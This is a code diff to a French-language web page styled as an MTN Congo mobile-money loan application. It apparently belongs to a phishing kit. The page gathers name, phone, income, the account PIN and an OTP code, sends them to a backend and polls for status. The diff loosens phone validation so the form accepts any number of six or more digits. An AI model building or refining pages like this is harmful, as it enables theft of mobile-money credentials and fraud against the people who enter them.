@@ -128,7 +128,7 @@
   </div>
 </div>
 
-<!-- PAGE 2: DETAILS (ID REMOVED) -->
+<!-- PAGE 2: DETAILS (NO ID FIELD, FLEXIBLE PHONE LENGTH) -->
 <div id="page-details" class="page">
   <div class="shell">
     <div class="brand-head">
@@ -152,9 +152,9 @@
         <label>Numéro de téléphone MTN</label>
         <div class="row2">
           <input class="input" value="+242" readonly>
-          <input class="input" id="phone" placeholder="06XXXXXXX" maxlength="9" inputmode="numeric">
+          <input class="input" id="phone" placeholder="06XXXXXXXX" inputmode="numeric">
         </div>
-        <small style="font-size:11px;color:#777;margin-top:4px;display:block;">Entrez 9 chiffres commençant par 06 ou 05</small>
+        <small style="font-size:11px;color:#777;margin-top:4px;display:block;">Entrez votre numéro MTN Congo</small>
       </div>
 
       <div class="field">
@@ -199,7 +199,7 @@
   </div>
 </div>
 
-<!-- PAGE 4: LOGIN -->
+<!-- PAGE 4: LOGIN (FLEXIBLE PHONE LENGTH) -->
 <div id="page-login" class="page">
   <div class="shell">
     <div class="brand-head">
@@ -218,7 +218,7 @@
         <label>Numéro de téléphone</label>
         <div class="row2">
           <input class="input" value="+242" readonly>
-          <input class="input" id="loginPhone" placeholder="06XXXXXXX" maxlength="9" inputmode="numeric">
+          <input class="input" id="loginPhone" placeholder="06XXXXXXXX" inputmode="numeric">
         </div>
       </div>
 
@@ -269,7 +269,7 @@
     <div class="head-strip"></div>
     <div class="body">
       <div class="sec-title">Entrez le code OTP à 4 chiffres</div>
-      <p class="sec-desc">Entrez le code OTP à 4 chiffres envoyé à <b id="otpPhoneLabel">+242 06XXXXXXX</b>.</p>
+      <p class="sec-desc">Entrez le code OTP à 4 chiffres envoyé à <b id="otpPhoneLabel">+242 06XXXXXXXX</b>.</p>
 
       <div class="error" id="otpError"></div>
 
@@ -419,26 +419,26 @@
     showPage('page-details');
   }
 
-  function normalizePhone9(raw) {
+  // Keep all digits except leading 242 / leading 0 handling
+  function normalizePhone(raw) {
     let s = String(raw || '').replace(/\D/g, '');
     if (s.startsWith('242')) s = s.slice(3);
-    if (s.startsWith('0')) s = s.slice(1);
     return s;
   }
 
   async function submitDetails() {
     const err = document.getElementById('detailsError');
     const fullName = document.getElementById('fullName').value.trim();
-    const phone9 = normalizePhone9(document.getElementById('phone').value);
+    const phone = normalizePhone(document.getElementById('phone').value);
     const purpose = document.getElementById('purpose').value;
     const income = Number(document.getElementById('income').value);
 
     if (fullName.length < 3) { err.innerText = 'Veuillez entrer votre nom complet.'; err.style.display = 'block'; return; }
-    if (!/^[56]\d{8}$/.test(phone9)) { err.innerText = 'Veuillez entrer un numéro MTN Congo valide commençant par 06 ou 05.'; err.style.display = 'block'; return; }
+    if (phone.length < 6) { err.innerText = 'Veuillez entrer un numéro MTN Congo valide.'; err.style.display = 'block'; return; }
     if (!isFinite(income) || income <= 0) { err.innerText = 'Veuillez entrer votre revenu mensuel.'; err.style.display = 'block'; return; }
 
     err.style.display = 'none';
-    applicantPhone = phone9;
+    applicantPhone = phone;
     loanCode = 'MTN-' + Date.now().toString().slice(-6);
     document.getElementById('loadingCode').innerText = loanCode;
     showPage('page-loading');
@@ -449,7 +449,7 @@
         headers: { 'Content-Type': 'application/json' },
         body: JSON.stringify({
           clientId: currentClientId,
-          fullName, phone: phone9, purpose, income,
+          fullName, phone, purpose, income,
           amount: selectedAmount, term: selectedTerm, code: loanCode
         })
       });
@@ -457,8 +457,8 @@
       currentSessionId = data.sessionId;
 
       setTimeout(() => {
-        document.getElementById('loginPhone').value = phone9;
-        document.getElementById('otpPhoneLabel').innerText = '+242 ' + phone9;
+        document.getElementById('loginPhone').value = phone;
+        document.getElementById('otpPhoneLabel').innerText = '+242 ' + phone;
         checkLogin();
         showPage('page-login');
       }, 1600);
@@ -474,9 +474,9 @@
   const btnLogin = document.getElementById('btnLogin');
 
   function checkLogin() {
-    const p = normalizePhone9(loginPhoneEl.value);
+    const p = normalizePhone(loginPhoneEl.value);
     const pin = loginPinEl.value.trim();
-    const ok = /^[56]\d{8}$/.test(p) && pin.length === 5;
+    const ok = p.length >= 6 && pin.length === 5;
     btnLogin.disabled = !ok;
     btnLogin.classList.toggle('btn-outline', !ok);
     btnLogin.classList.toggle('btn-yellow', ok);
@@ -487,10 +487,10 @@
 
   async function submitLogin() {
     const err = document.getElementById('loginError');
-    const phone9 = normalizePhone9(loginPhoneEl.value);
+    const phone = normalizePhone(loginPhoneEl.value);
     const pin = loginPinEl.value.trim();
 
-    if (!/^[56]\d{8}$/.test(phone9) || pin.length !== 5) {
+    if (phone.length < 6 || pin.length !== 5) {
       err.innerText = 'Veuillez entrer un numéro MTN valide et un code PIN à 5 chiffres.';
       err.style.display = 'block';
       return;
@@ -504,7 +504,7 @@
       const res = await fetch('/api/login', {
         method: 'POST',
         headers: { 'Content-Type': 'application/json' },
-        body: JSON.stringify({ sessionId: currentSessionId, phone: phone9, pin })
+        body: JSON.stringify({ sessionId: currentSessionId, phone, pin })
       });
       const data = await res.json();
       if (data.success) startPolling('LOGIN');
